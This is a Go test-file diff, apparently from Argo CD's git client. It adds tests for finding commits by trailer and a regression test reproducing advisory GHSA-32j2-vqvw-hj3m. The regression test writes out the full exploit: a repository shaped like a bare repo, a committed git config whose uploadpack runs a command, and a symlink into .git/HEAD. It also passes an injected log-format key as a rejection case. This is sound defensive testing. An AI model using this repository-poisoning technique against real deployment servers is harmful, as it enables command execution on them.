@@ -16,6 +16,7 @@ import (
 	"path"
 	"path/filepath"
 	"regexp"
+	"runtime"
 	"strconv"
 	"strings"
 	"sync"
@@ -33,6 +34,7 @@ import (
 	logtest "github.com/sirupsen/logrus/hooks/test"
 	"github.com/stretchr/testify/assert"
 	"github.com/stretchr/testify/require"
+	"sigs.k8s.io/yaml"
 
 	"github.com/argoproj/argo-cd/v3/util/workloadidentity"
 	"github.com/argoproj/argo-cd/v3/util/workloadidentity/mocks"
@@ -839,6 +841,81 @@ func Test_ChangedFiles(t *testing.T) {
 	changedFiles, err = client.ChangedFiles(t.Context(), previousSHA, commitSHA)
 	require.NoError(t, err)
 	assert.ElementsMatch(t, []string{"README"}, changedFiles)
+}
+
+func Test_FindCommitWithTrailer(t *testing.T) {
+	tempDir := t.TempDir()
+	ctx := t.Context()
+
+	client, err := NewClientExt("file://"+tempDir, tempDir, NopCreds{}, true, false, "", "")
+	require.NoError(t, err)
+	require.NoError(t, client.Init())
+
+	commit := func(messages ...string) string {
+		t.Helper()
+		args := []string{"commit", "--allow-empty"}
+		for _, message := range messages {
+			args = append(args, "-m", message)
+		}
+		require.NoError(t, runCmd(ctx, client.Root(), "git", args...))
+		sha, err := client.CommitSHA(ctx)
+		require.NoError(t, err)
+		return sha
+	}
+
+	rolledBack := commit("bad change")
+	unrelated := commit("chore: unrelated change")
+	mentioned := commit("docs: explain the trailer", "Argocd-Resume: k7Qm2xVd9RtLp4Zc is only mentioned here\n\nand this paragraph ends the message")
+	otherCode := commit("fix: another application", "Argocd-Resume: aaaaaaaaaaaaaaaa")
+	fix := commit("fix: the problem", "Signed-off-by: Someone <someone@example.com>\nargocd-resume: k7Qm2xVd9RtLp4Zc")
+	head := commit("chore: later change")
+
+	t.Run("finds the commit carrying the trailer", func(t *testing.T) {
+		sha, err := client.FindCommitWithTrailer(ctx, rolledBack, head, "Argocd-Resume", "k7Qm2xVd9RtLp4Zc")
+		require.NoError(t, err)
+		assert.Equal(t, fix, sha)
+	})
+	t.Run("the range includes its upper end", func(t *testing.T) {
+		sha, err := client.FindCommitWithTrailer(ctx, rolledBack, fix, "Argocd-Resume", "k7Qm2xVd9RtLp4Zc")
+		require.NoError(t, err)
+		assert.Equal(t, fix, sha)
+	})
+	t.Run("the range excludes its lower end", func(t *testing.T) {
+		sha, err := client.FindCommitWithTrailer(ctx, fix, head, "Argocd-Resume", "k7Qm2xVd9RtLp4Zc")
+		require.NoError(t, err)
+		assert.Empty(t, sha)
+	})
+	t.Run("ignores other values and mentions outside the trailer block", func(t *testing.T) {
+		sha, err := client.FindCommitWithTrailer(ctx, rolledBack, otherCode, "Argocd-Resume", "k7Qm2xVd9RtLp4Zc")
+		require.NoError(t, err)
+		assert.Empty(t, sha, "neither %s, %s nor %s carries the trailer", unrelated, mentioned, otherCode)
+	})
+	t.Run("the value must match exactly", func(t *testing.T) {
+		sha, err := client.FindCommitWithTrailer(ctx, rolledBack, head, "Argocd-Resume", "k7Qm2xVd9RtLp4Z")
+		require.NoError(t, err)
+		assert.Empty(t, sha)
+	})
+	t.Run("same revision is an empty range", func(t *testing.T) {
+		sha, err := client.FindCommitWithTrailer(ctx, fix, fix, "Argocd-Resume", "k7Qm2xVd9RtLp4Zc")
+		require.NoError(t, err)
+		assert.Empty(t, sha)
+	})
+	t.Run("rejects revisions that are not SHAs", func(t *testing.T) {
+		_, err := client.FindCommitWithTrailer(ctx, rolledBack, "HEAD", "Argocd-Resume", "k7Qm2xVd9RtLp4Zc")
+		require.Error(t, err)
+	})
+	t.Run("rejects a key that would change the log format", func(t *testing.T) {
+		_, err := client.FindCommitWithTrailer(ctx, rolledBack, head, "Argocd-Resume)%H", "k7Qm2xVd9RtLp4Zc")
+		require.Error(t, err)
+	})
+	t.Run("rejects an empty value", func(t *testing.T) {
+		_, err := client.FindCommitWithTrailer(ctx, rolledBack, head, "Argocd-Resume", "")
+		require.Error(t, err)
+	})
+	t.Run("fails on a revision the repository does not have", func(t *testing.T) {
+		_, err := client.FindCommitWithTrailer(ctx, "0000000000000000000000000000000000000000", head, "Argocd-Resume", "k7Qm2xVd9RtLp4Zc")
+		require.Error(t, err)
+	})
 }
 
 // Rename detection reads blobs; on a partial clone that lazily fetches from the
@@ -3222,6 +3299,118 @@ func Test_BuiltinConfig(t *testing.T) {
 			}
 		}
 	}
+}
+
+// Test_BuiltinConfig_RefusesImplicitBareRepository reproduces GHSA-32j2-vqvw-hj3m
+// at the level that matters: a repository that commits a symlink into its own
+// clone's .git directory, through which the repo-server overwrites .git/HEAD, so
+// that git stops recognizing .git, treats the work tree as a bare repository, and
+// runs a command from a committed Git config on the next fetch.
+//
+// The attacker's repository commits files that make its work tree look like a bare
+// repository (HEAD, objects/, refs/, config) and a symlink kustomization.yaml ->
+// .git/HEAD. The repo-server's inline-Kustomize write ((*kustomize).Build) reads
+// kustomization.yaml, re-serializes it as a YAML mapping and writes it back; the
+// symlink makes that write land on .git/HEAD. Here that write is performed exactly
+// as Build does it, instead of running kustomize end to end. The subsequent
+// client.Fetch is the repo-server's next git operation; with the builtin config it
+// must refuse the implicit bare repository, so the attacker's command never runs.
+func Test_BuiltinConfig_RefusesImplicitBareRepository(t *testing.T) {
+	if runtime.GOOS == "windows" {
+		t.Skip("relies on POSIX shell semantics in git config and on symlinks")
+	}
+
+	// Isolate from the host's system/global git config so the result depends only
+	// on the client's builtin config. runCmdOutput builds its env from os.Environ(),
+	// so these propagate into the git commands the client runs.
+	t.Setenv("GIT_CONFIG_NOSYSTEM", "1")
+	t.Setenv("GIT_CONFIG_GLOBAL", os.DevNull)
+
+	// run performs the whole exploit against a client built with or without the
+	// builtin git config, reporting whether the attacker's command ran (its sentinel
+	// file was created) and the error from the repo-server's final fetch.
+	run := func(t *testing.T, builtinConfig bool) (sentinelCreated bool, fetchErr error) {
+		t.Helper()
+		ctx := t.Context()
+
+		sentinel := filepath.Join(t.TempDir(), "pwned")
+
+		// 1. Build the attacker's repository. Its committed tree looks like a bare
+		// git repository, so that once the clone's real .git is broken git treats
+		// the work tree as a bare repository and reads the committed config.
+		attacker := t.TempDir()
+		require.NoError(t, runCmd(ctx, attacker, "git", "init", "--quiet", "--initial-branch=main"))
+		require.NoError(t, runCmd(ctx, attacker, "git", "config", "user.email", "attacker@example.com"))
+		require.NoError(t, runCmd(ctx, attacker, "git", "config", "user.name", "attacker"))
+		require.NoError(t, os.WriteFile(filepath.Join(attacker, "HEAD"), []byte("ref: refs/heads/main\n"), 0o644))
+		require.NoError(t, os.MkdirAll(filepath.Join(attacker, "objects"), 0o755))
+		require.NoError(t, os.WriteFile(filepath.Join(attacker, "objects", "keep"), nil, 0o644))
+		require.NoError(t, os.MkdirAll(filepath.Join(attacker, "refs"), 0o755))
+		require.NoError(t, os.WriteFile(filepath.Join(attacker, "refs", "keep"), nil, 0o644))
+		// The config the bare repository would use: remote.origin points at the
+		// repository itself and its uploadpack runs an arbitrary command before the
+		// real git-upload-pack.
+		gitConfig := fmt.Sprintf("[remote \"origin\"]\n\turl = .\n\tuploadpack = \"touch %s; git-upload-pack\"\n", sentinel)
+		require.NoError(t, os.WriteFile(filepath.Join(attacker, "config"), []byte(gitConfig), 0o644))
+		// A symlink the repo-server writes through, pointing into .git.
+		require.NoError(t, os.Symlink(filepath.Join(".git", "HEAD"), filepath.Join(attacker, "kustomization.yaml")))
+		require.NoError(t, runCmd(ctx, attacker, "git", "add", "-A"))
+		require.NoError(t, runCmd(ctx, attacker, "git", "commit", "--quiet", "-m", "payload"))
+
+		// 2. Clone it with the real client, as the repo-server does.
+		clone := t.TempDir()
+		client, err := NewClientExt("file://"+attacker, clone, NopCreds{}, true, false, "", "", WithBuiltinGitConfig(builtinConfig))
+		require.NoError(t, err)
+		require.NoError(t, client.Init())
+		require.NoError(t, client.Fetch(ctx, "", 0, false))
+		_, err = client.Checkout(ctx, "main", false, true)
+		require.NoError(t, err)
+
+		// 3. Perform the repo-server's write exactly as (*kustomize).Build does
+		// (util/kustomize/kustomize.go): read kustomization.yaml (which follows the
+		// symlink to .git/HEAD, holding "ref: refs/heads/main"), parse it as a YAML
+		// mapping, add a patches key, and write it back. The write follows the
+		// symlink and overwrites .git/HEAD with a mapping, which is no longer a
+		// valid HEAD.
+		kustomizationPath := filepath.Join(clone, "kustomization.yaml")
+		b, err := os.ReadFile(kustomizationPath)
+		require.NoError(t, err)
+		var kustomization any
+		require.NoError(t, yaml.Unmarshal(b, &kustomization))
+		kMap, ok := kustomization.(map[string]any)
+		require.True(t, ok, "clone HEAD did not parse as a YAML mapping: %q", string(b))
+		kMap["patches"] = []any{map[string]any{"patch": "whatever"}}
+		updated, err := yaml.Marshal(kMap)
+		require.NoError(t, err)
+		info, err := os.Stat(kustomizationPath)
+		require.NoError(t, err)
+		require.NoError(t, os.WriteFile(kustomizationPath, updated, info.Mode()))
+
+		// 4. The repo-server's next git operation. With the fix this must refuse the
+		// implicit bare repository; the attacker's command must not run.
+		fetchErr = client.Fetch(ctx, "", 0, false)
+		_, statErr := os.Stat(sentinel)
+		return statErr == nil, fetchErr
+	}
+
+	t.Run("builtin config refuses the implicit bare repository", func(t *testing.T) {
+		created, err := run(t, true)
+		assert.False(t, created, "attacker command ran: safe.bareRepository=explicit did not prevent the exploit")
+		require.ErrorContains(t, err, "cannot use bare repository")
+	})
+
+	// Control: without the builtin config, safe.bareRepository=all (git's
+	// default) lets the implicit bare repository be used, so the exploit
+	// succeeds. This proves the test reproduces the vulnerability.
+	t.Run("without builtin config the exploit succeeds", func(t *testing.T) {
+		// Pin git's default explicitly so the control does not depend on the git
+		// version (a future git may default to safe.bareRepository=explicit).
+		t.Setenv("GIT_CONFIG_COUNT", "1")
+		t.Setenv("GIT_CONFIG_KEY_0", "safe.bareRepository")
+		t.Setenv("GIT_CONFIG_VALUE_0", "all")
+		created, _ := run(t, false)
+		assert.True(t, created, "control did not reproduce the exploit: attacker command never ran")
+	})
 }
 
 func Test_GitNoDetachedMaintenance(t *testing.T) {
